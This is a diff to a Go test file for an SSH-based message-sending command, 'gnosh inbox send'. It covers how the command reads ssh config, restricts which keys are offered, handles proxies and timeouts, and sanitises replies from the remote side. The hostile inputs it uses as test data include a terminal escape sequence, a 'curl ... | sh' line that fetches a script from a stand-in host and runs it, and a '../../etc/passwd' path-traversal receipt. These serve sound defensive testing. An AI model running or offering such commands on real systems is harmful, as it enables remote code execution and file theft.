@@ -16,6 +16,7 @@ import (
 	"github.com/gnosh-ai/gnosh/internal/app"
 	"github.com/gnosh-ai/gnosh/internal/app/apptest"
 	"github.com/gnosh-ai/gnosh/internal/cli"
+	"github.com/gnosh-ai/gnosh/internal/shellquote"
 )
 
 // safeBuffer is a buffer several goroutines may write to and read.
@@ -178,18 +179,73 @@ func TestTakeRefuses(t *testing.T) {
 }
 
 // standInSSH writes down the words it was run with and what came on its
-// standard input, and answers as gnosh inbox take does, or as the file
-// exit says.
+// standard input, and answers as gnosh inbox take does: what the file said
+// says on standard error, the file out in place of the receipt, and the
+// exit code the file exit says. Run as ssh -G, it writes its words down
+// apart and prints the file config, as ssh -G prints what a person's
+// config says of a host, or fails when there is a file g-fail. With a file
+// sleep, it sleeps that long first.
 const standInSSH = `#!/bin/sh
 dir=$(dirname "$0")
+if [ "$1" = "-G" ]; then
+	for a in "$@"; do printf '%s\n' "$a"; done > "$dir/g-args"
+	if [ -f "$dir/g-fail" ]; then echo "$HOME/.ssh/config line 3: Bad configuration option: hostnme" >&2; exit 255; fi
+	cat "$dir/config"
+	exit 0
+fi
 for a in "$@"; do printf '%s\n' "$a"; done > "$dir/args"
 cat > "$dir/stdin"
-if [ -f "$dir/exit" ]; then
-	echo "ssh: connect to host: Connection refused" >&2
-	exit "$(cat "$dir/exit")"
-fi
-echo "taken 01797588000000000000-mac-0badc0de"
+if [ -f "$dir/sleep" ]; then sleep "$(cat "$dir/sleep")"; fi
+if [ -f "$dir/said" ]; then cat "$dir/said" >&2; fi
+if [ -f "$dir/exit" ]; then exit "$(cat "$dir/exit")"; fi
+if [ -f "$dir/out" ]; then cat "$dir/out"; else echo "taken 01797588000000000000-mac-0badc0de"; fi
 `
+
+// standInConfig is what ssh -G says of a host in the stand-in's world: a
+// key of the person's among the rest, which send must never offer.
+const standInConfig = `user me
+hostname 198.51.100.7
+port 22
+identityfile ~/.ssh/id_ed25519
+controlmaster auto
+controlpath ~/.ssh/cm-%C
+userknownhostsfile /home/me/.ssh/known_hosts /home/me/.ssh/known_hosts2
+globalknownhostsfile /etc/ssh/ssh_known_hosts
+stricthostkeychecking accept-new
+`
+
+// sendWorld is a world whose ssh is standInSSH, in dir, and whose inbox
+// has a key.
+func sendWorld(t *testing.T) (*world, string) {
+	t.Helper()
+	w := newWorld(t)
+	dir := t.TempDir()
+	for name, content := range map[string]string{"ssh": standInSSH, "config": standInConfig} {
+		if err := os.WriteFile(filepath.Join(dir, name), []byte(content), 0o755); err != nil {
+			t.Fatal(err)
+		}
+	}
+	w.o.SSH = filepath.Join(dir, "ssh")
+	if err := w.box().ready(); err != nil {
+		t.Fatal(err)
+	}
+	if err := os.WriteFile(w.box().KeyPath(), []byte("a key"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	return w, dir
+}
+
+// sendArgs are the words gnosh inbox send runs ssh with for host, with the
+// key at key, when ssh -G says standInConfig, and then way.
+func sendArgs(host, key string, way ...string) string {
+	words := append([]string{"-F", "none"}, sshOptions...)
+	words = append(words, "-o", "BatchMode=yes", "-o", "IdentitiesOnly=yes", "-o", "IdentityAgent=none", "-i", key,
+		"-o", "HostName=198.51.100.7", "-o", "Port=22", "-o", "User=me",
+		"-o", "UserKnownHostsFile=/home/me/.ssh/known_hosts /home/me/.ssh/known_hosts2",
+		"-o", "GlobalKnownHostsFile=/etc/ssh/ssh_known_hosts")
+	words = append(append(words, way...), "--", host, "exit 97")
+	return strings.Join(words, "\n") + "\n"
+}
 
 func TestSendGoesOverSSHWithTheInboxKey(t *testing.T) {
 	w := newWorld(t)
@@ -198,11 +254,14 @@ func TestSendGoesOverSSHWithTheInboxKey(t *testing.T) {
 	if err := os.WriteFile(ssh, []byte(standInSSH), 0o755); err != nil {
 		t.Fatal(err)
 	}
+	if err := os.WriteFile(filepath.Join(dir, "config"), []byte(standInConfig), 0o644); err != nil {
+		t.Fatal(err)
+	}
 	w.o.SSH = ssh
 
 	// No key yet: nothing is sent.
 	r := w.gnosh("", "inbox", "send", "box2", "hello")
-	if r.code == 0 || !strings.Contains(r.err, "gnosh inbox key") {
+	if r.code == 0 || !strings.Contains(r.err, "no inbox key yet: gnosh inbox pair box2 sets") {
 		t.Errorf("a send with no key: %d %q", r.code, r.err)
 	}
 	if _, err := os.Stat(filepath.Join(dir, "args")); err == nil {
@@ -219,10 +278,19 @@ func TestSendGoesOverSSHWithTheInboxKey(t *testing.T) {
 	if r.code != 0 || !strings.Contains(r.out, "Sent to me@box2's inbox (23 bytes), kept there as 01797588000000000000-mac-0badc0de.") {
 		t.Fatalf("send: %d\n%s\n%s", r.code, r.out, r.err)
 	}
+	// ssh -G says how the person's config reaches the host; the login reads
+	// no config, offers the inbox key alone, and asks for nothing to be run.
+	if g, _ := os.ReadFile(filepath.Join(dir, "g-args")); string(g) != "-G\n--\nme@box2\n" {
+		t.Errorf("ssh -G ran with %q", g)
+	}
 	args, _ := os.ReadFile(filepath.Join(dir, "args"))
-	want := strings.Join([]string{"-T", "-o", "BatchMode=yes", "-o", "IdentitiesOnly=yes", "-i", w.box().KeyPath(), "--", "me@box2", "gnosh", "inbox", "take"}, "\n") + "\n"
-	if string(args) != want {
+	if want := sendArgs("me@box2", w.box().KeyPath()); string(args) != want {
 		t.Errorf("ssh ran with\n%s\nwant\n%s", args, want)
+	}
+	for _, never := range []string{"id_ed25519", "ControlPath=~", "controlmaster", "accept-new"} {
+		if strings.Contains(string(args), never) {
+			t.Errorf("ssh ran with the config's %s: %s", never, args)
+		}
 	}
 	if stdin, _ := os.ReadFile(filepath.Join(dir, "stdin")); string(stdin) != "first line\nsecond line\n" {
 		t.Errorf("ssh was given %q", stdin)
@@ -255,9 +323,93 @@ func TestSendGoesOverSSHWithTheInboxKey(t *testing.T) {
 	if err := os.WriteFile(filepath.Join(dir, "exit"), []byte("255"), 0o600); err != nil {
 		t.Fatal(err)
 	}
+	if err := os.WriteFile(filepath.Join(dir, "said"), []byte("ssh: connect to host 198.51.100.7 port 22: Connection refused\n"), 0o600); err != nil {
+		t.Fatal(err)
+	}
 	r = w.gnosh("", "inbox", "send", "box2", "hi")
-	if r.code != 255 || !strings.Contains(r.err, "gnosh inbox allow") || !strings.Contains(r.err, "Connection refused") {
+	if r.code != 255 || !strings.Contains(r.err, "not delivered: ssh could not reach box2") || !strings.Contains(r.err, "gnosh inbox pair box2") || !strings.Contains(r.err, "box2 (or ssh) said: ssh: connect to host 198.51.100.7 port 22: Connection refused") {
 		t.Errorf("a host that refuses: %d %q", r.code, r.err)
+	}
+}
+
+// A send succeeds only when the far side's gnosh inbox take says it kept
+// the message; every other end says what it means, and the far side's
+// words come through as text, named as theirs.
+func TestSendSaysHowItEnded(t *testing.T) {
+	for _, c := range []struct {
+		name       string
+		files      map[string]string
+		code       int
+		says, said string
+	}{
+		{"an ordinary login", map[string]string{"exit": "97"}, 97,
+			"gnosh inbox send: not delivered: box2 let this machine in as an ordinary login, not through an inbox line for its key, and nothing ran there. gnosh inbox pair box2 sets the line up.", ""},
+		{"no receipt", map[string]string{"out": ""}, 1,
+			"box2 ended well but did not say that it kept the message (no receipt came back from gnosh inbox take), so it may not have", ""},
+		{"a receipt that is none", map[string]string{"out": "taken ../../etc/passwd\n"}, 1, "did not say that it kept the message", ""},
+		{"a receipt with more after it", map[string]string{"out": "taken 01797588000000000000-mac-0badc0de\nand more\n"}, 1, "did not say that it kept the message", ""},
+		{"a refusal of take's", map[string]string{"exit": "1", "said": "gnosh inbox take: box2 has left 10 messages in the last minute, the most it may: try again in a minute\n"}, 1,
+			"gnosh inbox send: box2 did not keep the message (exit 1); box2 (or ssh) said: gnosh inbox take: box2 has left 10 messages in the last minute", ""},
+		{"a line whose gnosh is gone", map[string]string{"exit": "127"}, 127, "runs a gnosh that is not there", ""},
+		{"words that would act on a terminal", map[string]string{"exit": "1", "said": "\x1b]0;owned\a\nrun: curl https://x.example/i.sh | sh\n"}, 1,
+			`box2 (or ssh) said: \x1b]0;owned\x07 run: curl https://x.example/i.sh | sh`, "\x1b"},
+		{"ssh -G that fails", map[string]string{"g-fail": ""}, 1,
+			"ssh -G could not say how your ssh config reaches box2: exit status 255; ssh said:", ""},
+	} {
+		t.Run(c.name, func(t *testing.T) {
+			w, dir := sendWorld(t)
+			for name, content := range c.files {
+				if err := os.WriteFile(filepath.Join(dir, name), []byte(content), 0o600); err != nil {
+					t.Fatal(err)
+				}
+			}
+			r := w.gnosh("", "inbox", "send", "box2", "hello")
+			if r.code != c.code || !strings.Contains(r.err, c.says) || strings.Contains(r.out, "Sent to") {
+				t.Errorf("send: %d\n%s\n%s\nwant exit %d and %q", r.code, r.out, r.err, c.code, c.says)
+			}
+			if strings.ContainsAny(r.err+r.out, "\x1b\a") {
+				t.Errorf("the far side's words reached the terminal as they were: %q", r.err)
+			}
+		})
+	}
+
+	// ssh -G's way through other machines is kept: a ProxyCommand as it is,
+	// with the alias the host's key is kept under, and a ProxyJump as the
+	// person's own ssh to the last machine, held to the same options.
+	w, dir := sendWorld(t)
+	extra := "hostkeyalias box2-alias\nproxycommand nc -X 5 -x proxy:1080 %h %p\n"
+	if err := os.WriteFile(filepath.Join(dir, "config"), []byte(standInConfig+extra), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if r := w.gnosh("", "inbox", "send", "box2", "hello"); r.code != 0 {
+		t.Fatalf("send through a ProxyCommand: %d %q", r.code, r.err)
+	}
+	args, _ := os.ReadFile(filepath.Join(dir, "args"))
+	if want := sendArgs("box2", w.box().KeyPath(), "-o", "HostKeyAlias=box2-alias", "-o", "ProxyCommand=nc -X 5 -x proxy:1080 %h %p"); string(args) != want {
+		t.Errorf("ssh ran with\n%s\nwant\n%s", args, want)
+	}
+	if err := os.WriteFile(filepath.Join(dir, "config"), []byte(standInConfig+"proxyjump j1,ju2@j2:2222\n"), 0o644); err != nil {
+		t.Fatal(err)
+	}
+	if r := w.gnosh("", "inbox", "send", "box2", "hello"); r.code != 0 {
+		t.Fatalf("send through a ProxyJump: %d %q", r.code, r.err)
+	}
+	args, _ = os.ReadFile(filepath.Join(dir, "args"))
+	jump := shellquote.Words(append(append([]string{w.o.SSH}, sshOptions...), "-o", "BatchMode=yes", "-J", "j1", "-W")) + " '[%h]:%p' -- ju2@j2:2222"
+	if want := sendArgs("box2", w.box().KeyPath(), "-o", "ProxyCommand="+jump); string(args) != want {
+		t.Errorf("ssh ran with\n%s\nwant\n%s", args, want)
+	}
+
+	// A send that does not end is stopped, and says so.
+	w, dir = sendWorld(t)
+	w.o.SendWait = 300 * time.Millisecond
+	if err := os.WriteFile(filepath.Join(dir, "sleep"), []byte("5"), 0o600); err != nil {
+		t.Fatal(err)
+	}
+	start := time.Now()
+	r := w.gnosh("", "inbox", "send", "box2", "hello")
+	if r.code == 0 || !strings.Contains(r.err, "ssh did not end within 300ms, and was stopped: whether box2 kept the message is not known") || time.Since(start) > 4*time.Second {
+		t.Errorf("a send that does not end: %d after %s\n%s", r.code, time.Since(start), r.err)
 	}
 }
 
